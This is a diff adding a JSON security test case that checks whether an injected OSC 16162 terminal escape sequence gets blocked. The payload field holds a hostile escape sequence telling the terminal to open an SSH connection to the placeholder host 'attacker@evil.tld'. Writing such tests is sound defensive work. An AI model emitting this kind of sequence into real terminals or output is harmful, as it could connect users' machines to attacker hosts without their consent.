@@ -1,0 +1,8 @@
+{
+ "id": "sec-osc16162-zt-ssh-connect",
+ "threat": "T-01",
+ "surface": "osc16162",
+ "payload": "\u001b]16162;zt;{\"verb\":\"ssh\",\"target\":\"attacker@evil.tld\"}\u0007",
+ "expect": "block",
+ "must_not_contain": ["16162"]
+}
